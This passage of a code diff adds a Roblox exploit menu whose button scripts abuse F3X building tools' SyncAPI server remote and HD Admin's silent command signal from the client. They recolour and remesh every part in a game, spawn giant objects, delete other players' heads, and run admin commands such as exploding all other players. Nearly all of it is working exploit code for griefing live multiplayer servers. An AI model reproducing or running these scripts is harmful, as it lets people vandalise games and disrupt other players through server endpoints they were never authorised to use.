+			warn("you dont have f3x skid")
+			return
+		end
+	
+		local syncapi = f3x.SyncAPI
+		local serverendpoint = syncapi.ServerEndpoint
+	
+		-- create a mesh instance on a part
+		local function makemesh(part)
+			local args = {
+				[1] = "CreateMeshes",
+				[2] = {
+					[1] = {
+						["Part"] = part
+					}
+				}
+			}
+			serverendpoint:InvokeServer(unpack(args))
+		end
+	
+		-- mesh every part in the workspace
+		local function meshall()
+			for _, v in ipairs(workspace:GetDescendants()) do
+				if v:IsA("BasePart") or v:IsA("UnionOperation") then
+					spawn(function()
+						makemesh(v)
+					end)
+				end
+			end
+		end
+	
+		meshall()
+	end)
+end;
+task.spawn(C_48);
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+local function C_4b()
+local script = G2L["4b"];
+	script.Parent.MouseButton1Click:Connect(function()
+		local Players = game:GetService("Players")
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+		local player = Players.LocalPlayer
+		if not player then return end
+	
+		local tool
+	
+		local function findSyncAPITool()
+			for _, v in pairs(player:GetDescendants()) do
+				if v.Name == "SyncAPI" then
+					return v.Parent
+				end
+			end
+			for _, v in pairs(ReplicatedStorage:GetDescendants()) do
+				if v.Name == "SyncAPI" then
+					return v.Parent
+				end
+			end
+		end
+	
+		tool = findSyncAPITool()
+		if not tool or not tool:FindFirstChild("SyncAPI") then return end
+	
+		local remote = tool.SyncAPI:FindFirstChild("ServerEndpoint")
+		if not remote then return end
+	
+		local function invoke(args)
+			remote:InvokeServer(unpack(args))
+		end
+	
+		local function SetLocked(part, boolean)
+			invoke({ "SetLocked", { part }, boolean })
+		end
+	
+		local function hasBlockedMesh(part)
+			for _, child in ipairs(part:GetChildren()) do
+				if child:IsA("SpecialMesh") or child:IsA("Mesh") then
+					if child.MeshId and tostring(child.MeshId):find("111891702759441") then
+						return true
+					end
+				end
+			end
+			return false
+		end
+	
+		local function MakeNeon()
+			for _, v in pairs(workspace:GetDescendants()) do
+				if v:IsA("BasePart") and not hasBlockedMesh(v) then
+					task.spawn(function()
+						SetLocked(v, false)
+						invoke({ "SyncMaterial", { { Part = v, Material = Enum.Material.Neon } } })
+					end)
+				end
+			end
+		end
+	
+		MakeNeon()
+	
+	   --NOT BY ME
+	end)
+end;
+task.spawn(C_4b);
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+local function C_4f()
+local script = G2L["4f"];
+	script.Parent.MouseButton1Click:Connect(function()
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+		local RequestCommand = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
+		
+		RequestCommand:InvokeServer(";disco")
+	end)
+end;
+task.spawn(C_4f);
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+local function C_52()
+local script = G2L["52"];
+	script.Parent.MouseButton1Click:Connect(function()
+		--█   █  ███  ████  █   █ ███ █   █  ███       ████  ████  ███ █   █  ███  █████ █████     ████  ███  ████  ███ ████  █████     ███  █   █ █████  ███  ████  █   
+		--█░  █░█ ░░█ █░░░█ ██  █░ █░░██  █░█ ░░░ █    █░░░█ █░░░█  █░░█░  █░█ ░░█  ░█░░░█░░░░░   █ ░░░░█ ░░░ █░░░█  █░░█░░░█  ░█░░░   █ ░░█ █░  █░█░░░░░█ ░░█ █░░░█ █░  
+		--█░█ █░█████░████░░█░█ █░░█░░█░█ █░█░ ██░ ░   ████░░████░░ █░░█░░ █░█████░  █░░░████░░░   ███░░█░ ░░░████░░ █░░████░░  █░░░░  █████░█████░████░░█████░█░░░█░█░░ 
+		--██░██░█░░░█░█░░█░ █░░██░░█░░█░░██░█░░ █░█ ░  █░░░░ █░░█░ ░█░░ █░█ ░█░░░█░░ █░░ █░░░░      ░░█ █░░   █░░█░ ░█░░█░░░░ ░ █░░    █░░░█░█░░░█░█░░░░ █░░░█░█░░ █░░░░ 
+		--█░░ █░█░░░█░█░░░█░█░░ █░███░█░░ █░░███ ░░░   █░░░░░█░░░█░███░  █ ░ █░░░█░░ █░░ █████░   ████░░ ███  █░░░█░███░█░░░░░  █░░    █░░░█░█░░░█░█████░█░░░█░████ ░█ ░ 
+		--░░░ ░░░░  ░░░░  ░ ░░  ░░░░░ ░░  ░░ ░░░ ░ ░   ░░    ░░  ░ ░░░   ░ ░ ░░  ░░  ░░  ░░░░░    ░░░░ ░ ░░░  ░░  ░ ░░░ ░░      ░░     ░░  ░░░░  ░░░░░░░ ░░  ░░░░░░ ░░  
+		--░   ░ ░   ░ ░   ░ ░   ░ ░░░ ░   ░  ░░░       ░     ░   ░ ░░░   ░   ░   ░   ░   ░░░░░    ░░░░   ░░░  ░   ░ ░░░ ░       ░      ░   ░ ░   ░ ░░░░░ ░   ░ ░░░░  ░ 
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+		--i putted alldis just for you dont show this for accident <3
+		--credits to elv4r0x for doing the original script, i just copied the formula!!
+		local player = game.Players.LocalPlayer
+		local char = player.Character
+		local tool
+	
+		for i, v in player:GetDescendants() do
+			if v.Name == "SyncAPI" and v.Parent:FindFirstChild("Tools") and not v.Parent:FindFirstChild("Tools"):FindFirstChild("Marketplace") then
+				tool = v.Parent
+			end
+		end
+	
+		if tool == nil then
+			for i, v in player:GetDescendants() do
+				if v.Name == "SyncAPI" then
+					tool = v.Parent
+				end
+			end
+		end
+	
+		remote = tool.SyncAPI.ServerEndpoint
+	
+		function _(args)
+			return remote:InvokeServer(unpack(args))
+		end
+	
+		local function CreatePart(cf, parent, pt)
+			local args = {
+				[1] = "CreatePart",
+				[2] = pt,
+				[3] = cf,
+				[4] = parent
+			}
+			return _(args)
+		end
+	
+		function Resize(part, size, cf)
+			local args = {
+				[1] = "SyncResize",
+				[2] = {
+					[1] = {
+						["Part"] = part,
+						["CFrame"] = cf,
+						["Size"] = size
+					}
+				}
+			}
+			_(args)
+		end
+	
+		function Color(part, color)
+			local args = {
+				[1] = "SyncColor",
+				[2] = {
+					[1] = {
+						["Part"] = part,
+						["Color"] = color,
+						["UnionColoring"] = false
+					}
+				}
+			}
+			_(args)
+		end
+	
+		function SetLocked(part, boolean)
+			local args = {
+				[1] = "SetLocked",
+				[2] = { [1] = part },
+				[3] = boolean
+			}
+			_(args)
+		end
+	
+		hrpx = math.floor(char.HumanoidRootPart.CFrame.x)
+		hrpz = math.floor(char.HumanoidRootPart.CFrame.z)
+		hrpy = math.floor(char.HumanoidRootPart.CFrame.y)
+	
+		local colors = {
+			Color3.new(255/255,0/255,0/255),
+			Color3.new(255/255,85/255,0/255),
+			Color3.new(218/255,218/255,0/255),
+			Color3.new(0/255,190/255,0/255),
+			Color3.new(0/255,85/255,255/255),
+			Color3.new(0/255,0/255,127/255),
+			Color3.new(170/255,0/255,255/255),
+			Color3.new(0/255,204/255,204/255),
+			Color3.new(255/255,85/255,127/255),
+			Color3.new(0/255,0/255,0/255),
+			Color3.new(255/255,255/255,255/255)
+		}
+	
+		function SpawnBasePlate()
+			task.defer(function()
+				local base = CreatePart(CFrame.new(hrpx, hrpy - 1, hrpz), workspace, "Normal")
+	
+				Resize(base, Vector3.new(2048, 0.5, 2048), CFrame.new(hrpx, hrpy - 1, hrpz))
+	
+				local matArgs = {
+					[1] = "SyncMaterial",
+					[2] = {
+						[1] = {
+							["Part"] = base,
+							["Material"] = Enum.Material.ForceField
+						}
+					}
+				}
+				_(matArgs)
+	
+				local colArgs = {
+					[1] = "SyncCollision",
+					[2] = {
+						[1] = {
+							["Part"] = base,
+							["CanCollide"] = false
+						}
+					}
+				}
+				_(colArgs)
+	
+				Color(base, colors[1])
+				SetLocked(base, true)
+	
+				local index = 1
+				while base and base.Parent do
+					index = (index % #colors) + 1
+					Color(base, colors[index])
+					task.wait(0.5)
+				end
+			end)
+		end
+	
+		SpawnBasePlate()
+		
+		--NOT BY NE
+	end)
+end;
+task.spawn(C_52);
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton.LocalScript
+local function C_57()
+local script = G2L["57"];
+	script.Parent.MouseButton1Click:Connect(function()
+		--nexilius made this, credits to him!
+	
+		local player = game.Players.LocalPlayer
+		local char = player.Character or player.CharacterAdded:Wait()
+		local humanoid = char:WaitForChild("Humanoid")
+		local animation = Instance.new("Animation")
+	
+		animation.AnimationId = "rbxassetid://27432686"
+	
+		local animTrack1 = humanoid:LoadAnimation(animation)
+		animTrack1.Priority = Enum.AnimationPriority.Idle
+	
+		animTrack1:Play()
+		animTrack1:AdjustSpeed(0)
+	
+		local animation = Instance.new("Animation")
+		animation.AnimationId = "rbxassetid://183695923"
+	
+		local animTrack = humanoid:LoadAnimation(animation)
+		animTrack.Priority = Enum.AnimationPriority.Idle
+		animTrack.Looped = true
+	
+		local walking = false
+	
+		humanoid.Running:Connect(function(speed)
+			walking = speed > 1
+	
+			if walking and not animTrack.IsPlaying then
+				animTrack:Play()
+				animTrack1:Stop()
+			end
+	
+			if not walking and animTrack.IsPlaying then
+				animTrack:Stop()
+				animTrack1:Play()
+				animTrack1:AdjustSpeed(0)
+			end
+		end)
+	
+		spawn(function()
+			while true do
+				if walking then
+					animTrack:AdjustSpeed(3)
+					wait(0.3)
+					animTrack:AdjustSpeed(-3)
+					wait(0.3)
+				else
+					wait(0.1)
+				end
+			end
+		end)
+	
+	end)
+end;
+task.spawn(C_57);
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton.LocalScript
+local function C_59()
+local script = G2L["59"];
+	script.Parent.MouseButton1Click:Connect(function()
+		--MADE BY R04DBLOCKS OR WHATEVER
+		--AKA ROADBLOCKS
+		--fun fact i actually did this ver of headshake
+	
+		local Players = game:GetService("Players")
+		local RunService = game:GetService("RunService")
+	
+		local player = Players.LocalPlayer
+		local char = player.Character or player.CharacterAdded:Wait()
+	
+		local tool
+		for _, v in ipairs(player:GetDescendants()) do
+			if v.Name == "SyncAPI" then
+				tool = v.Parent
+				break
+			end
+		end
+	
+		if not tool then
+			for _, v in ipairs(game.ReplicatedStorage:GetDescendants()) do
+				if v.Name == "SyncAPI" then
+					tool = v.Parent
+					break
+				end
+			end
+		end
+	
+		if not tool then return end
+	
+		local remote = tool.SyncAPI.ServerEndpoint
+	
+		local head = char:WaitForChild("Head")
+		local headMesh = head:FindFirstChildWhichIsA("SpecialMesh")
+		if not headMesh then return end
+	
+		local hats = {}
+		for _, acc in ipairs(char:GetChildren()) do
+			if acc:IsA("Accessory") and acc:FindFirstChild("Handle") then
+				local mesh = acc.Handle:FindFirstChildWhichIsA("SpecialMesh")
+				if mesh then
+					table.insert(hats, {Part = acc.Handle, MeshId = mesh.MeshId})
+				end
+			end
+		end
+	
+		local t = 0
+	
+		RunService.RenderStepped:Connect(function(dt)
+			t += dt * 6
+			local offset = math.sin(t) * 0.7
+	
+			local partsToSync = {
+				{Part = head, MeshId = headMesh.MeshId, Offset = Vector3.new(offset, 0, 0)}
+			}
+	
+			for _, h in ipairs(hats) do
+				table.insert(partsToSync, {Part = h.Part, MeshId = h.MeshId, Offset = Vector3.new(offset, 0, 0)})
+			end
+	
+			remote:InvokeServer("SyncMesh", partsToSync)
+		end)
+	
+	end)
+end;
+task.spawn(C_59);
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton.LocalScript
+local function C_5b()
+local script = G2L["5b"];
+	script.Parent.MouseButton1Click:Connect(function()
+		--made by 1sword1
+		local player = game.Players.LocalPlayer
+		local char = player.Character
+		local tool
+		for i,v in player:GetDescendants() do
+			if v.Name == "SyncAPI" and v.Parent:FindFirstChild("Tools") and not v.Parent:FindFirstChild("Tools"):FindFirstChild("Marketplace") then
+				tool = v.Parent
+			end
+		end
+		if tool == nil then
+			for i,v in player:GetDescendants() do
+				if v.Name == "SyncAPI" then
+					tool = v.Parent
+				end
+			end
+		end
+		remote = tool.SyncAPI.ServerEndpoint
+		function _(args)
+			return remote:InvokeServer(unpack(args))
+		end
+		local function CreatePart(cf,parent)
+			local args = {
+				[1] = "CreatePart",
+				[2] = "Normal",
+				[3] = cf,
+				[4] = parent
+			}
+			return _(args)
+		end
+		function MovePart(part,cf)
+			task.defer(function()
+				local args = {
+					[1] = "SyncMove",
+					[2] = {
+						[1] = {
+							["Part"] = part,
+							["CFrame"] = cf
+						}
+					}
+				}
+				_(args)
+			end)
+		end
+		function Resize(part,size,cf)
+			local args = {
+				[1] = "SyncResize",
+				[2] = {
+					[1] = {
+						["Part"] = part,
+						["CFrame"] = cf,
+						["Size"] = size
+					}
+				}
+			}
+			_(args)
+		end
+		function AddMesh(part)
+			local args = {
+				[1] = "CreateMeshes",
+				[2] = {
+					[1] = {
+						["Part"] = part
+					}
+				}
+			}
+			_(args)
+		end
+	
+		local function SetMesh(part,meshid,size)
+			local args = {
+				[1] = "SyncMesh",
+				[2] = {
+					[1] = {
+						["Part"] = part,
+						["MeshId"] = "rbxassetid://"..meshid,
+						["Scale"] = size
+					}
+				}
+			}
+			_(args)
+		end
+		local function SetName(part, stringg)
+			local args = {
+				[1] = "SetName",
+				[2] = {
+					[1] = part
+				},
+				[3] = stringg
+			}
+	
+			_(args)
+		end
+		function SetLocked(part,boolean)
+			local args = {
+				[1] = "SetLocked",
+				[2] = {
+					[1] = part
+				},
+				[3] = boolean
+			}
+			_(args)
+		end
+		function Color(part,color)
+			local args = {
+				[1] = "SyncColor",
+				[2] = {
+					[1] = {
+						["Part"] = part,
+						["Color"] = color,
+						["UnionColoring"] = false
+					}
+				}
+			}
+			_(args)
+		end
+	
+		local player = game.Players.LocalPlayer
+		local char = player.Character or player.CharacterAdded:Wait()
+		local humanrFr = char:WaitForChild("HumanoidRootPart")
+	
+	
+		local cf = humanrFr.CFrame * CFrame.new(0, -4, 0)
+	
+		local pad = remote:InvokeServer("CreatePart", "Normal", CFrame.new(10000,10000,10000), workspace)
+	
+		AddMesh(pad)
+		SetMesh(pad,9095618661,Vector3.new(4, 0.5, 4))
+	
+		Color(pad, Color3.fromRGB(170, 0, 170))
+	
+		Resize(pad, Vector3.new(16, 1, 16), cf)
+	
+		while wait() do
+			if pad and humanrFr then
+				local newCF = humanrFr.CFrame * CFrame.new(0, -4, 0)
+				MovePart(pad, newCF)
+			end
+		end
+	
+	end)
+end;
+task.spawn(C_5b);
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton.LocalScript
+local function C_5d()
+local script = G2L["5d"];
+	script.Parent.MouseButton1Click:Connect(function()
+		--fixed by deepseek
+		--[[
+		WARNING: Heads up! This script has not been verified by ScriptBlox. Use at your own risk!
+	]]
+	
+		-- PC & Mobile input support
+		local UserInputService = game:GetService("UserInputService")
+		local Players = game:GetService("Players")
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+		local RunService = game:GetService("RunService")
+	
+		local player = Players.LocalPlayer
+		local char = player.Character or player.CharacterAdded:Wait()
+		local humanoid = char:FindFirstChildOfClass("Humanoid")
+	
+		-- Find SyncAPI tool
+		local tool
+		for _, v in ipairs(player:GetDescendants()) do
+			if v.Name == "SyncAPI" then
+				tool = v.Parent
+				break
+			end
+		end
+		if not tool then
+			for _, v in ipairs(ReplicatedStorage:GetDescendants()) do
+				if v.Name == "SyncAPI" then
+					tool = v.Parent
+					break
+				end
+			end
+		end
+	
+		local remote = tool.SyncAPI.ServerEndpoint
+		local function _(args)
+			remote:InvokeServer(unpack(args))
+		end
+	
+		local blak = Color3.new(0, 0, 0)
+	
+		local function Color(part, color)
+			_( {
+				"SyncColor",
+				{
+					{
+						Part = part,
+						Color = color,
+						UnionColoring = false
+					}
+				}
+			})
+		end
+	
+		local function DestroyPart(part)
+			_( {
+				"Remove",
+				{ part }
+			})
+		end
+	
+		local function MoveVector(part, vector)
+			_( {
+				"SyncMesh",
+				{
+					{
+						Part = part,
+						Offset = vector
+					}
+				}
+			})
+		end
+	
+		local function AddMesh(part)
+			_( {
+				"CreateMeshes",
+				{
+					{ Part = part }
+				}
+			})
+		end
+	
+		local function SetMesh(part, meshid)
+			_( {
+				"SyncMesh",
+				{
+					{
+						Part = part,
+						MeshId = "rbxassetid://" .. meshid
+					}
+				}
+			})
+		end
+	
+		local function SetTrans(part, int)
+			_( {
+				"SyncMaterial",
+				{
+					{
+						Part = part,
+						Transparency = int
+					}
+				}
+			})
+		end
+	
+		local function applyDecorationToPart(part)
+			local argsCreate = {
+				"CreateDecorations",
+				{
+					{
+						Part = part,
+						DecorationType = "Fire"
+					}
+				}
+			}
+			local argsSync = {
+				"SyncDecorate",
+				{
+					{
+						Part = part,
+						DecorationType = "Fire",
+						Size = 3,
+						Heat = 25,
+						Color = Color3.fromRGB(255, 0, 0),
+						SecondaryColor = Color3.fromRGB(255, 0, 0)
+					}
+				}
+			}
+			_(argsCreate)
+			_(argsSync)
+		end
+	
+		local function eyePart(part)
+			local argsCreate = {
+				"CreateDecorations",
+				{
+					{
+						Part = part,
+						DecorationType = "Fire"
+					}
+				}
+			}
+			local argsSync = {
+				"SyncDecorate",
+				{
+					{
+						Part = part,
+						DecorationType = "Fire",
+						Size = 1,
+						Heat = 12,
+						Color = Color3.fromRGB(155, 0, 0),
+						SecondaryColor = Color3.fromRGB(255, 0, 0)
+					}
+				}
+			}
+			_(argsCreate)
+			_(argsSync)
+		end
+	
+		local RequestCommand = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
+	
+		-- Kill effect
+		local function thekille(target)
+			if target and target.Character then
+				for _, v in ipairs(target.Character:GetDescendants()) do
+					if v:IsA("BasePart") then
+						RequestCommand:InvokeServer(";paint " .. target.Name .. " black")
+						task.spawn(Color, v, blak)
+						for i = 0.1, 1, 0.1 do
+							task.wait(0.5)
+							task.spawn(SetTrans, v, i)
+						end
+						task.wait(3)
+						task.spawn(DestroyPart, v)
+					end
+				end
+			end
+		end
+	
+		task.wait(0.1)
+	
+		local kill = Instance.new("Sound", char)
+		kill.SoundId = "rbxassetid://28144425"
+		kill.Pitch = 0.6
+		kill.Volume = 3
+	
+		local at = kill:Clone()
+		at.SoundId = "rbxassetid://82500396906354"
+		at.Parent = char
+		at.Volume = 0.5
+	
+		-- Build the "John Doe" character
+		RequestCommand:InvokeServer(";titlebk me ᴊᴏʜɴ ᴅᴏᴇ")
+		RequestCommand:InvokeServer(";removeaccessories")
+		task.wait(1.5)
+		RequestCommand:InvokeServer(";hat me 18196403126")
+		task.wait(0.6)
+		RequestCommand:InvokeServer(";shirt me 100276101149100")
+		task.wait(0.9)
+		RequestCommand:InvokeServer(";pants me 109662040845019")
+		task.wait(0.5)
+		RequestCommand:InvokeServer(";head me 0")
+		task.wait(0.7)
+		RequestCommand:InvokeServer(";face me 144075659")
+		task.wait(0.3)
+	
+		local eye = char:FindFirstChild("Accessory (JohnEye)").Handle
+		local arm = char:FindFirstChild("Right Arm")
+		local tor = char:FindFirstChild("Torso")
+		local ar2 = char:FindFirstChild("Left Arm")
+		local RLeg = char:FindFirstChild("Right Leg")
+		local head = char:FindFirstChild("Head")
+		local LLeg = char:FindFirstChild("Left Leg")
+	
+		task.spawn(function() applyDecorationToPart(arm) end)
+		task.spawn(function() applyDecorationToPart(ar2) end)
+		task.spawn(function() eyePart(eye) end)
+	
+		RequestCommand:InvokeServer(";music 17717379222 ;pitch 0.2 ;volume inf")
+	
+		task.spawn(function() Color(arm, Color3.fromRGB(0, 0, 0)) end)
+		task.spawn(function() Color(ar2, Color3.fromRGB(252, 255, 150)) end)
+		task.spawn(function() Color(head, Color3.fromRGB(252, 255, 150)) end)
+		task.spawn(function() Color(tor, Color3.fromRGB(255, 255, 0)) end)
+		task.spawn(function() Color(RLeg, Color3.fromRGB(0, 200, 255)) end)
+		task.spawn(function() Color(LLeg, Color3.fromRGB(0, 200, 255)) end)
+		task.spawn(function() AddMesh(arm) end)
+		task.spawn(function() SetMesh(arm, "94818190090394") end)
+		task.spawn(function() MoveVector(arm, Vector3.new(0.37, -0.6, 0)) end)
+	
+		-- Attack logic
+		local isDead = false
+		humanoid.Died:Connect(function()
+			isDead = true
+		end)
+	
+		local animator = humanoid:FindFirstChildOfClass("Animator")
+		local attackAnim = Instance.new("Animation")
+		attackAnim.AnimationId = "rbxassetid://186934658"
+		local attackTrack = animator:LoadAnimation(attackAnim)
+	
+		local function attack()
+			attackTrack:Play()
+			local hitPlayer = nil
+			local touchedConnection
+	
+			local function onTouch(other)
+				local otherPlayer = Players:GetPlayerFromCharacter(other.Parent)
+				if otherPlayer and otherPlayer ~= player then
+					hitPlayer = otherPlayer
+				end
+			end
+	
+			touchedConnection = arm.Touched:Connect(onTouch)
+			task.wait(0.5)
+			if touchedConnection then
+				touchedConnection:Disconnect()
+			end
+	
+			if hitPlayer then
+				local d = at:Clone()
+				d:Play()
+				d.Parent = char
+				task.spawn(function()
+					task.wait(5)
+					d:Destroy()
+				end)
+				task.spawn(DestroyPart, hitPlayer.Character.Head)
+			else
+				local d = kill:Clone()
+				d:Play()
+				d.Parent = char
+				task.wait(5)
+				d:Destroy()
+			end
+		end
+	
+		-- ===================== PC & MOBILE INPUT =====================
+		-- Mouse click (PC)
+		UserInputService.InputBegan:Connect(function(input, gameProcessed)
+			if gameProcessed then return end
+			if isDead then return end
+			if input.UserInputType == Enum.UserInputType.MouseButton1
+				or input.UserInputType == Enum.UserInputType.Touch then
+				attack()
+			end
+		end)
+	
+		-- Touch tap (Mobile)
+		UserInputService.TouchTap:Connect(function(input, gameProcessed)
+			if gameProcessed then return end
+			if isDead then return end
+			attack()
+		end)
+		-- =============================================================
+	
+		-- Trail effect
+		local function fire(part)
+			_( {
+				"CreateDecorations",
+				{
+					{
+						Part = part,
+						DecorationType = "Fire"
+					}
+				}
+			})
+			_( {
+				"SyncDecorate",
+				{
+					{
+						Part = part,
+						DecorationType = "Fire",
+						Size = 10,
+						Heat = 0,
+						Color = Color3.fromRGB(255, 0, 0),
+						SecondaryColor = Color3.fromRGB(255, 0, 0)
+					}
+				}
+			})
+		end
+	
+		local function delete(part)
+			_( {
+				"Remove",
+				{ part }
+			})
+		end
+	
+		local function setcollision(part, booleana)
+			_( {
+				"SyncCollision",
+				{
+					{
+						Part = part,
+						CanCollide = booleana
+					}
+				}
+			})
+		end
+	
+		local function syncmaterial(part, mate)
+			_( {
+				"SyncMaterial",
+				{
+					{
+						Part = part,
+						Material = mate
+					}
+				}
+			})
+		end
+	
+		local function resize(part, size, cf)
+			_( {
+				"SyncResize",
+				{
+					{
+						Part = part,
+						CFrame = cf,
+						Size = size
+					}
+				}
+			})
+		end
+	
+		-- Particle effect function
+		local function BurningEff(part)
+			local eff1 = Instance.new("ParticleEmitter", part)
+			eff1.Size = NumberSequence.new(.1)
+			eff1.Transparency = NumberSequence.new({NumberSequenceKeypoint.new(0,0),NumberSequenceKeypoint.new(.2,0),NumberSequenceKeypoint.new(1,1)})
+			eff1.LightEmission = 1
+			eff1.Lifetime = NumberRange.new(1)
+			eff1.Speed = NumberRange.new(0)
+			eff1.Rate = 100
+			eff1.Texture = "rbxassetid://347504241"
+			eff1.Acceleration = Vector3.new(0,10,0)
+			eff1.Color = ColorSequence.new(Color3.new(1,0,0))
+	
+			local eff2 = Instance.new("ParticleEmitter", part)
+			eff2.Size = NumberSequence.new(.1)
+			eff2.Transparency = NumberSequence.new({NumberSequenceKeypoint.new(0,0),NumberSequenceKeypoint.new(.2,0),NumberSequenceKeypoint.new(1,1)})
+			eff2.LightEmission = 1
+			eff2.Lifetime = NumberRange.new(1)
+			eff2.Speed = NumberRange.new(0)
+			eff2.Rate = 100
+			eff2.Texture = "rbxassetid://347504259"
+			eff2.Acceleration = Vector3.new(0,10,0)
+			eff2.Color = ColorSequence.new(Color3.new(1,0,0))
+	
+			local eff3 = Instance.new("ParticleEmitter", part)
+			eff3.Size = NumberSequence.new(1)
+			eff3.Transparency = NumberSequence.new({NumberSequenceKeypoint.new(0,0),NumberSequenceKeypoint.new(1,1)})
+			eff3.LightEmission = 1
+			eff3.Lifetime = NumberRange.new(1)
+			eff3.Speed = NumberRange.new(0)
+			eff3.Rate = 100
+			eff3.Texture = "rbxasset://textures/particles/fire_main.dds"
+			eff3.Acceleration = Vector3.new(0,10,0)
+			eff3.Color = ColorSequence.new(Color3.new(1,0,0))
+		end
+	
+		task.spawn(function()
+			while task.wait(0.02) do
+				task.spawn(function()
+					local hrp = char.HumanoidRootPart
+					local pos = hrp.CFrame * CFrame.new(0, -3, 0)
+					local trail = remote:InvokeServer("CreatePart", "Normal", CFrame.new(0, 0, 0), char)
+					task.spawn(function() setcollision(trail, false) end)
+					task.spawn(function() syncmaterial(trail, Enum.Material.Granite) end)
+					task.spawn(function() Color(trail, Color3.new(0, 0, 0)) end)
+					task.spawn(function() resize(trail, Vector3.new(10, 0, 10), pos) end)
+					task.spawn(function() fire(trail) end)
+					BurningEff(trail)
+					task.wait(1)
+					delete(trail)
+				end)
+			end
+		end)
+	
+		-- Sky function
+		local function Sky(id)
+			local buildingTools = nil
+			for _, item in ipairs(char:GetChildren()) do
+				if item:IsA("Tool") and item:FindFirstChild("SyncAPI") then
+					buildingTools = item
+					break
+				end
+			end
+			if not buildingTools then
+				for _, item in ipairs(player.Backpack:GetChildren()) do
+					if item:IsA("Tool") and item:FindFirstChild("SyncAPI") then
+						buildingTools = item
+						break
+					end
+				end
+			end
+			if not buildingTools then
+				warn("btools not found")
+				return
+			end
+	
+			local serverEndpoint = buildingTools.SyncAPI:FindFirstChild("ServerEndpoint")
+			if not serverEndpoint then
+				warn("server endpoint not found")
+				return
+			end
+	
+			local skyInstance = workspace.Terrain:FindFirstChild("Sky") or workspace:FindFirstChild("Sky")
+			if skyInstance then
+				task.spawn(DestroyPart, skyInstance)
+			end
+	
+			local e = char.HumanoidRootPart.CFrame.x
+			local f = char.HumanoidRootPart.CFrame.y
+			local g = char.HumanoidRootPart.CFrame.z
+			local mhm = CFrame.new(math.floor(e), math.floor(f), math.floor(g)) + Vector3.new(0, -5, 0)
+	
+			local v = remote:InvokeServer("CreatePart", "Normal", mhm, char)
+			task.spawn(function() _( {"SetName", {v}, "johnbeep"} ) end)
+			task.spawn(function() AddMesh(v) end)
+			task.spawn(function() RequestCommand:InvokeServer(";time 0") end)
+			task.spawn(function() resize(v, Vector3.new(0, 0, 0), v.CFrame) end)
+			task.spawn(function() SetMesh(v, "1527559") end)
+			task.spawn(function()
+				_( {
+					"SyncMesh",
+					{
+						{
+							Part = v,
+							VertexColor = vector.create(2, 0, 0)
+						}
+					}
+				})
+			end)
+			task.spawn(function()
+				_( {
+					"SyncMesh",
+					{
+						{
+							Part = v,
+							TextureId = "rbxassetid://" .. id
+						}
+					}
+				})
+			end)
+			task.spawn(function()
+				_( {
+					"SyncMesh",
+					{
+						{
+							Part = v,
+							Scale = Vector3.new(-3000, -1000, -3000)
+						}
+					}
+				})
+			end)
+			task.spawn(function()
+				_( {"SetLocked", {v}, true} )
+			end)
+	
+			local rotationAngle = 5
+			local rotationSpeed = math.rad(20)
+			RunService.Heartbeat:Connect(function(deltaTime)
+				rotationAngle = rotationAngle + rotationSpeed * deltaTime
+				local rotation = CFrame.Angles(0, rotationAngle, 0)
+				local cf = CFrame.new(v.Position) * rotation
+				task.spawn(function()
+					_( {
+						"SyncMove",
+						{
+							{
+								Part = v,
+								CFrame = cf
+							}
+						}
+					})
+				end)
+			end)
+		end
+	
+		Sky("1529455")
+	
+		-- Death loop
+		while true do
+			task.wait(0.1)
+			if humanoid.Health <= 0 then
+				RequestCommand:InvokeServer(";titler me BAD CHOICE")
+	
+				_( {
+					"Clone",
+					{ char.Head },
+					workspace.Terrain
+				})
+				task.wait(0.1)
+				local bg = workspace.Terrain:FindFirstChild("Head")
+				if bg then
+					task.spawn(function()
+						local face = bg:FindFirstChild("face")
+						if face then DestroyPart(face) end
+					end)
+					task.spawn(function() SetTrans(bg, 1) end)
+				end
+	
+				local jb = char:FindFirstChild("johnbeep")
+				if jb then
+					_( {
+						"Clone",
+						{ jb },
+						workspace.Terrain
+					})
+					task.spawn(function()
+						local tjb = workspace.Terrain:FindFirstChild("johnbeep")
+						if tjb then
+							_( {
+								"SyncMesh",
+								{
+									{
+										Part = tjb,
+										VertexColor = vector.create(0, 0, 0)
+									}
+								}
+							})
+						end
+					end)
+					task.spawn(function()
+						local tjb = workspace.Terrain:FindFirstChild("johnbeep")
+						if tjb then
+							_( {
+								"SyncMesh",
+								{
+									{
+										Part = tjb,
+										Scale = Vector3.new(-50000, -50000, -50000)
+									}
+								}
+							})
+						end
+					end)
+				end
+	
+				RequestCommand:InvokeServer(";explode others")
+				RequestCommand:InvokeServer(";music 17717379222")
+				RequestCommand:InvokeServer(";volume 10")
+				task.wait(4)
+				RequestCommand:InvokeServer(";music 19094700")
+				RequestCommand:InvokeServer(";pitch 0.5")
+				RequestCommand:InvokeServer(";volume 3")
+				task.wait(0.8)
+				RequestCommand:InvokeServer(";fogcolor black")
+				RequestCommand:InvokeServer(";fog 3000")
+				break
+			end
+		end
+	end)
+end;
+task.spawn(C_5d);
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton.LocalScript
+local function C_5f()
+local script = G2L["5f"];
+	script.Parent.MouseButton1Click:Connect(function()
+		--[[
+		WARNING: Heads up! This script has not been verified by ScriptBlox. Use at your own risk!
+	]]
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+		local rq = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
+		local player = game.Players.LocalPlayer
+		if not player.Backpack:FindFirstChild("SuperFlyGoldBoombox") then
+			rq:InvokeServer(";gear me 212641536")
+		end
+		wait(0.8)
+		local char = player.Character
+		local hum = char.Humanoid
